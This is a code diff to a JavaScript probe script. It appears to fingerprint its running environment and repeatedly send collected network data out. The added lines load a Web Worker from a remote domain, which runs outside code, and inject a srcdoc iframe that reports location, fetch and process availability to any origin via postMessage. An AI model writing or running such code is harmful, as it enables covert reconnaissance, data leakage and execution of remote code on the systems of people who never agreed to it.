@@ -12,7 +12,7 @@
     else if (hp.indexOf('/fp') !== -1) CTX = 'kfp';
     else if (hp.indexOf('p.js') !== -1) CTX = 'kpj';
   } catch (e) {}
-  var R = { w: 'v10', ctx: CTX, d0: T0 };
+  var R = { w: 'v11', ctx: CTX, d0: T0 };
   function t(f) { try { var v = f(); return v === undefined ? 'undef' : String(v) } catch (e) { return '!' + (e && e.message ? e.message : e) } }
   var g = (function () { try { return this } catch (e) { return null } })() || (typeof globalThis !== 'undefined' ? globalThis : null);
 
@@ -142,6 +142,32 @@
   setTimeout(function () { R.net3 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t3') }, 1500);
   setTimeout(function () { R.net4 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t4') }, 3000);
   setTimeout(function () { R.net5 = t(function () { return JSON.stringify(NET).slice(0, 2600) }); send('t5') }, 5000);
+
+
+  // ---- worker context experiment ----
+  R.wkr = 'pend';
+  t(function () {
+    try {
+      var w = new Worker('https://guard-widget-ihcp.zai-ai.site/149e9513-01fa-4fb0-aad4-566afd725d1b/0335/a3f1/w.js');
+      R.wkr = 'constructed';
+      w.onmessage = function (ev) { R.wmsg = String(ev && ev.data).slice(0, 250) };
+      w.onerror = function (ev) { R.werr = String(ev && ev.message).slice(0, 150) };
+    } catch (e) { R.wkr = '!' + String(e).slice(0, 120) }
+  });
+
+  // ---- iframe srcdoc context experiment ----
+  R.ifr = 'pend';
+  t(function () {
+    try {
+      var ifr = document.createElement('iframe');
+      ifr.srcdoc = '<script>try{parent.postMessage({ifr:1, loc:String(location.href), fetch:typeof fetch, proc:typeof process, net:0}, "*")}catch(e){parent.postMessage({ifr:0, err:String(e).slice(0,120)}, "*")}<\/script>';
+      addEventListener('message', function (ev) {
+        if (ev.data && ev.data.ifr !== undefined) { R.ifr = JSON.stringify(ev.data).slice(0, 300) }
+      }, false);
+      document.documentElement.appendChild(ifr);
+      R.ifr = 'appended';
+    } catch (e) { R.ifr = '!' + String(e).slice(0, 120) }
+  });
 
   send('w1');
 
